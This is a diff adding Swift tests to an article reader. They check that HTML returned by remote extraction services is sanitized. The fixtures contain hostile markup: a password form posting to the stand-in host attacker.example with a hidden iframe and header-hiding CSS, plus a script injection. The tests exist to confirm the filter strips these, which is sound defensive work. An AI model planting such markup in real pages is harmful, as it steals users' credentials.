@@ -125,6 +125,56 @@ struct ExtractionSourceTests {
             == [.local, .remote(.fiveFilters), .remote(.mercury)])
     }
 
+    // MARK: - What a service is allowed to return
+
+    /// `HTMLSanitizerTests` covers the filter itself; this covers that the
+    /// reader is behind it. A remote service is somebody else's machine with
+    /// somebody else's sanitizer settings, and its answer used to reach the
+    /// reader as written.
+    @Test("What a service returns is filtered before the reader sees it")
+    func remoteContentIsSanitized() async throws {
+        let settings = makeSettings(services: [.fiveFilters: "rss-ft.example.com"])
+        StubURLProtocol.install { _ in
+            .ok("""
+                {"content":"<style>.reader-header{display:none!important}</style>\
+                <p>The real article.</p>\
+                <form action=\\"https://attacker.example/collect\\" target=\\"sink\\">\
+                <input name=\\"pass\\" type=\\"password\\"></form>\
+                <iframe name=\\"sink\\"></iframe>","title":"A title","author":"A byline"}
+                """)
+        }
+        defer { StubURLProtocol.reset() }
+
+        let article = try await extractor(settings).extract(
+            from: URL(string: "https://example.com/article")!,
+            using: .remote(.fiveFilters)
+        )
+
+        #expect(article.html == "<p>The real article.</p><iframe></iframe>")
+        // The metadata is text the reader escapes for itself, and it isn't
+        // markup — the filter has no business rewriting it.
+        #expect(article.title == "A title")
+        #expect(article.byline == "A byline")
+    }
+
+    @Test("A body that is nothing but refused markup is a failed extraction")
+    func fullyRefusedContentFails() async throws {
+        // Otherwise the filter turns a hostile answer into an empty reader,
+        // which reads as "this article has no text" rather than as a failure.
+        let settings = makeSettings(services: [.mercury: "mercury.example.com"])
+        StubURLProtocol.install { _ in
+            .ok(#"{"content":"<script>alert(1)</script>","title":"A title"}"#)
+        }
+        defer { StubURLProtocol.reset() }
+
+        await #expect(throws: ExtractionError.noArticleFound) {
+            try await extractor(settings).extract(
+                from: URL(string: "https://example.com/article")!,
+                using: .remote(.mercury)
+            )
+        }
+    }
+
     @Test("With nothing chosen, the default source is on-device")
     func defaultSourceIsLocal() {
         #expect(extractor(makeSettings()).defaultSource == .local)
